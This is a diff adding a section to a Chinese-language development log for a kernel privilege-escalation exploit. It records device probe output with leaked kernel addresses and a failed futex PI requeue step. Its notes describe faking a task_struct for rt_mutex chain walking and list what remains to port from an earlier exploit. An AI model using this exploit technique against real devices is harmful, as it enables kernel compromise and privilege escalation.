@@ -452,3 +452,25 @@ skb 数据区 = 32448 + 320 = 32768，正好一块 order-3，512 个报文（约
 仍未验证：这些报文是否真的抢到了刚丢弃的那块 32 KiB。AF_UNIX 的报文可以用
 `recv(MSG_PEEK)` 读回，所以链路跑通后可以用 HLK 的"捕获 owner"手法在同一批
 socket 上确认。
+
+### 页内假 task 的探针：泄漏与解析都成功，走链时内核崩溃（`dev-probe-r2`）
+
+```
+[ks] pile attempt 1: made=1024 latency=7161 (13.7x)
+[ks] MM_LEAKED=0xffffffecc5bc6c80
+[ks] pile attempt 1: made=1024 latency=8724 (16.7x)
+[ks] MM_LEAKED=0xffffffee2c573f00
+[probe] mm_b=0xffffffecc5bc6c80 S=0xffffffee2c570000 start_stack(before)=0x7ffeca1de0
+[gl] CMP_REQUEUE_PI=-1 errno=35 (Resource deadlock avoided)
+（此后设备 offline）
+```
+
+- 调低 `KS_PILE_MIN_X` 到 8、`KS_PILE_ATTEMPTS` 到 10 后，真机连续两次泄漏成功；
+- `/proc/<pid>/stat` 第 28 字段解析成功（`0x7ffeca1de0`，正常的用户栈地址）；
+- 但把 `waiter->task` 指向页内全零假 task（`S+0x1000`）后，走链**把内核搞崩**——
+  说明 `rt_mutex_adjust_prio_chain` 对这个"task"的字段要求不止 pi_lock/pi_waiters
+  （很可能走到了 `rt_mutex_setprio` → 调度器），全零假 task 不够，需要 HLK 那种
+  完整构造（`ghost1.c` 的 PAGE_PAYLOAD_SLIDE）。
+
+**结论**：真机上"回收 + 写原语"的验证仍缺一块，且每次失败都会让设备重启。
+继续需要设备在线，并把 HLK 的 fake task 完整移植过来。
